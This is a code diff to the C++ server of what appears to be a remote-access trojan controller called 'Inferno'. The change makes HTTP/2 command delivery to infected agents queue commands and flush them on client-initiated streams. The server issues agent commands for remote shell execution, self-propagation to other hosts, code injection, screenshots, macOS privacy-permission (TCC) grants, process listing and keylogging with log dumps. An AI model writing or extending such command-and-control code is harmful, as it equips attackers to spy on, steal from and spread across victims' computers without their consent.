@@ -102,9 +102,8 @@ void Server::run() {
                 client.socket.sendPacket(static_cast<uint16_t>(Opcode::PING), "");
             }
 #ifdef INFERNO_HAVE_NGHTTP2
-            for (auto& h2c : m_http2_clients) {
-                sendToHttp2Client(h2c.http2_id, static_cast<uint16_t>(Opcode::PING), "");
-            }
+            // HTTP/2: server cannot initiate streams; PING is piggybacked
+            // on responses to client-initiated streams.
 #endif
         }
 
@@ -323,9 +322,9 @@ void Server::processHttp2Packet(Http2ClientContext& client) {
 
         uint16_t opcode = packet_opt->getOpcode();
         const auto& payload = packet_opt->getPayload();
-        std::string payload_str(payload.begin(), payload.end());
+    std::string payload_str(payload.begin(), payload.end());
 
-        QString client_label = QString("h2-%1").arg(client.http2_id);
+    QString client_label = QString("h2-%1").arg(client.http2_id);
 
         if (opcode == static_cast<uint16_t>(Opcode::SYS_RES_INFO)) {
             emit agentConnected(client_label, QString::fromStdString(payload_str));
@@ -416,6 +415,8 @@ void Server::processHttp2Packet(Http2ClientContext& client) {
         size_t packet_size = sizeof(PacketHeader) + packet_opt->getWirePayloadSize();
         client.buffer.erase(client.buffer.begin(), client.buffer.begin() + packet_size);
     }
+
+    flushPendingH2Commands(client.http2_id);
 }
 
 Server::Http2ClientContext* Server::findHttp2Client(int http2_id) {
@@ -447,12 +448,34 @@ int Server::sendToHttp2Client(int http2_id, uint16_t opcode, const std::string& 
     return m_http2.sendResponse(http2_id, data.data(), data.size());
 }
 
+void Server::enqueueH2Command(int http2_id, uint16_t opcode, const std::string& payload) {
+    std::lock_guard<std::mutex> lock(m_h2_mutex);
+    auto* ctx = findHttp2Client(http2_id);
+    if (ctx) {
+        ctx->pending_commands.push_back({opcode, payload});
+    }
+}
+
+void Server::flushPendingH2Commands(int http2_id) {
+    std::lock_guard<std::mutex> lock(m_h2_mutex);
+    auto* ctx = findHttp2Client(http2_id);
+    if (!ctx || ctx->pending_commands.empty()) return;
+
+    while (!ctx->pending_commands.empty()) {
+        auto [opcode, payload] = ctx->pending_commands.front();
+        ctx->pending_commands.pop_front();
+        sendToHttp2Client(http2_id, opcode, payload);
+    }
+}
+
 #else
 
 void Server::onHttp2Data(int, const uint8_t*, size_t) {}
 void Server::processHttp2Packet(Http2ClientContext&) {}
 Server::Http2ClientContext* Server::findHttp2Client(int) { return nullptr; }
 int Server::sendToHttp2Client(int, uint16_t, const std::string&) { return -1; }
+void Server::enqueueH2Command(int, uint16_t, const std::string&) {}
+void Server::flushPendingH2Commands(int) {}
 
 #endif
 
@@ -472,25 +495,18 @@ static bool sendToTcpClient(std::vector<Server::ClientContext>& clients,
 }
 
 #ifdef INFERNO_HAVE_NGHTTP2
+static std::mutex g_h2_cmd_mutex;
+
 static bool sendToH2Client(std::vector<Server::Http2ClientContext>& h2_clients,
-                            Http2Server& http2, const QString& ip,
+                            const QString& ip,
                             uint16_t opcode, const std::string& payload) {
     QString prefix = "h2-";
     if (!ip.startsWith(prefix)) return false;
     int h2_id = QStringView(ip).mid(prefix.size()).toInt();
+    std::lock_guard<std::mutex> lock(g_h2_cmd_mutex);
     for (auto& c : h2_clients) {
         if (c.http2_id == h2_id) {
-            std::vector<uint8_t> data;
-            if (c.malleable) {
-                Packet p(opcode, payload, c.session_key, c.send_counter);
-                data = p.serialize();
-                ++c.send_counter;
-            } else {
-                Packet p(opcode, payload);
-                data = p.serialize();
-            }
-            if (data.empty()) return false;
-            http2.sendResponse(h2_id, data.data(), data.size());
+            c.pending_commands.push_back({opcode, payload});
             return true;
         }
     }
@@ -507,7 +523,7 @@ void Server::sendShellCommand(const QString& ip, const QString& cmd) {
     payload.append(cmd_str);
     if (!sendToTcpClient(m_clients, ip, static_cast<uint16_t>(Opcode::CMD_EXEC), payload)) {
 #ifdef INFERNO_HAVE_NGHTTP2
-        sendToH2Client(m_http2_clients, m_http2, ip, static_cast<uint16_t>(Opcode::CMD_EXEC), payload);
+        sendToH2Client(m_http2_clients, ip, static_cast<uint16_t>(Opcode::CMD_EXEC), payload);
 #endif
     }
 }
@@ -518,7 +534,7 @@ void Server::sendPropagationCommand(const QString& ip, uint8_t cmd, const QStrin
     payload.append(target.toStdString());
     if (!sendToTcpClient(m_clients, ip, static_cast<uint16_t>(Opcode::PROPAGATE), payload)) {
 #ifdef INFERNO_HAVE_NGHTTP2
-        sendToH2Client(m_http2_clients, m_http2, ip, static_cast<uint16_t>(Opcode::PROPAGATE), payload);
+        sendToH2Client(m_http2_clients, ip, static_cast<uint16_t>(Opcode::PROPAGATE), payload);
 #endif
     }
 }
@@ -526,7 +542,7 @@ void Server::sendPropagationCommand(const QString& ip, uint8_t cmd, const QStrin
 void Server::sendInjectCommand(const QString& ip, const QString& targetPath) {
     if (!sendToTcpClient(m_clients, ip, static_cast<uint16_t>(Opcode::INJECT), targetPath.toStdString())) {
 #ifdef INFERNO_HAVE_NGHTTP2
-        sendToH2Client(m_http2_clients, m_http2, ip, static_cast<uint16_t>(Opcode::INJECT), targetPath.toStdString());
+        sendToH2Client(m_http2_clients, ip, static_cast<uint16_t>(Opcode::INJECT), targetPath.toStdString());
 #endif
     }
 }
@@ -535,7 +551,7 @@ void Server::sendScreenshotCommand(const QString& ip, uint8_t subtype) {
     std::string payload(1, static_cast<char>(subtype));
     if (!sendToTcpClient(m_clients, ip, static_cast<uint16_t>(Opcode::SCREENSHOT_REQ), payload)) {
 #ifdef INFERNO_HAVE_NGHTTP2
-        sendToH2Client(m_http2_clients, m_http2, ip, static_cast<uint16_t>(Opcode::SCREENSHOT_REQ), payload);
+        sendToH2Client(m_http2_clients, ip, static_cast<uint16_t>(Opcode::SCREENSHOT_REQ), payload);
 #endif
     }
 }
@@ -543,7 +559,7 @@ void Server::sendScreenshotCommand(const QString& ip, uint8_t subtype) {
 void Server::sendTccGrantCommand(const QString& ip, const QString& bundleId) {
     if (!sendToTcpClient(m_clients, ip, static_cast<uint16_t>(Opcode::TCC_GRANT), bundleId.toStdString())) {
 #ifdef INFERNO_HAVE_NGHTTP2
-        sendToH2Client(m_http2_clients, m_http2, ip, static_cast<uint16_t>(Opcode::TCC_GRANT), bundleId.toStdString());
+        sendToH2Client(m_http2_clients, ip, static_cast<uint16_t>(Opcode::TCC_GRANT), bundleId.toStdString());
 #endif
     }
 }
@@ -551,7 +567,7 @@ void Server::sendTccGrantCommand(const QString& ip, const QString& bundleId) {
 void Server::requestProcessList(const QString& ip) {
     if (!sendToTcpClient(m_clients, ip, static_cast<uint16_t>(Opcode::PROC_LIST_REQ), "")) {
 #ifdef INFERNO_HAVE_NGHTTP2
-        sendToH2Client(m_http2_clients, m_http2, ip, static_cast<uint16_t>(Opcode::PROC_LIST_REQ), "");
+        sendToH2Client(m_http2_clients, ip, static_cast<uint16_t>(Opcode::PROC_LIST_REQ), "");
 #endif
     }
 }
@@ -560,7 +576,7 @@ void Server::toggleKeylogger(const QString& ip, bool active) {
     Opcode op = active ? Opcode::KEYLOG_START : Opcode::KEYLOG_STOP;
     if (!sendToTcpClient(m_clients, ip, static_cast<uint16_t>(op), "")) {
 #ifdef INFERNO_HAVE_NGHTTP2
-        sendToH2Client(m_http2_clients, m_http2, ip, static_cast<uint16_t>(op), "");
+        sendToH2Client(m_http2_clients, ip, static_cast<uint16_t>(op), "");
 #endif
     }
 }
@@ -568,7 +584,7 @@ void Server::toggleKeylogger(const QString& ip, bool active) {
 void Server::requestKeylogDump(const QString& ip) {
     if (!sendToTcpClient(m_clients, ip, static_cast<uint16_t>(Opcode::KEYLOG_DUMP), "")) {
 #ifdef INFERNO_HAVE_NGHTTP2
-        sendToH2Client(m_http2_clients, m_http2, ip, static_cast<uint16_t>(Opcode::KEYLOG_DUMP), "");
+        sendToH2Client(m_http2_clients, ip, static_cast<uint16_t>(Opcode::KEYLOG_DUMP), "");
 #endif
     }
 }
